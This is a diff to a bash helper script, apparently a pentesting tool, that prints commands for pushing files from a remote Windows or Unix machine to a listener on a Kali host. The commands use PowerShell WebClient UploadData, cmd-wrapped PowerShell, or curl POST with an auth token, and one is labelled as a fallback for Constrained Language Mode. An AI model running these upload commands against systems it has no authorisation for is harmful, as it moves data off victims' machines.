@@ -147,7 +147,7 @@ while [[ -z "$port" ]]; do
   if [[ "$mode" == pull ]]; then
     prompt 'Port to host on the REMOTE machine' 8000
   else
-    prompt 'Port to listen on the LOCAL (Kali) receiver' 8000
+    prompt 'Port to listen on the LOCAL (Kali) receiver' 8080
   fi
   if valid_port "$REPLY"; then port="$REPLY"; else printf 'Invalid port. Enter 1-65535.\n' >&2; fi
 done
@@ -300,9 +300,9 @@ else
     if [[ "$remote_os" == windows ]]; then
       ps_push_url="$(ps_quote "$push_url")"
       ps_token="$(ps_quote "$auth_token")"
-      ps_cmd="\$wc=New-Object Net.WebClient;\$wc.Headers.Add('X-Auth-Token',$ps_token);\$b=[IO.File]::ReadAllBytes($ps_filepath);[Text.Encoding]::ASCII.GetString(\$wc.UploadData($ps_push_url,'POST',\$b))"
+      ps_cmd="try{\$wc=New-Object Net.WebClient;\$wc.Headers.Add('X-Auth-Token',$ps_token);\$b=[IO.File]::ReadAllBytes($ps_filepath);[Text.Encoding]::ASCII.GetString(\$wc.UploadData($ps_push_url,'POST',\$b))}catch{\$_.Exception.Message}"
       option 'PowerShell (Net.WebClient UploadData)' "$ps_cmd"
-      option 'CMD wrapping PowerShell' "powershell -NoP -Command $(cmd_quote "$ps_cmd")"
+      option 'CMD only (cmd.exe — do NOT run inside PowerShell)' "powershell -NoP -Command $(cmd_quote "$ps_cmd")"
       option 'Windows curl.exe (CLM fallback)' "curl.exe -fsS -X POST -H $(cmd_quote "X-Auth-Token: $auth_token") --data-binary @$(cmd_quote "$remote_filepath") $(cmd_quote "$push_url")"
     else
       option 'curl (Raw POST)' "curl -fsS -X POST -H $(sh_quote "X-Auth-Token: $auth_token") --data-binary @${q_filepath} $(sh_quote "$push_url")"
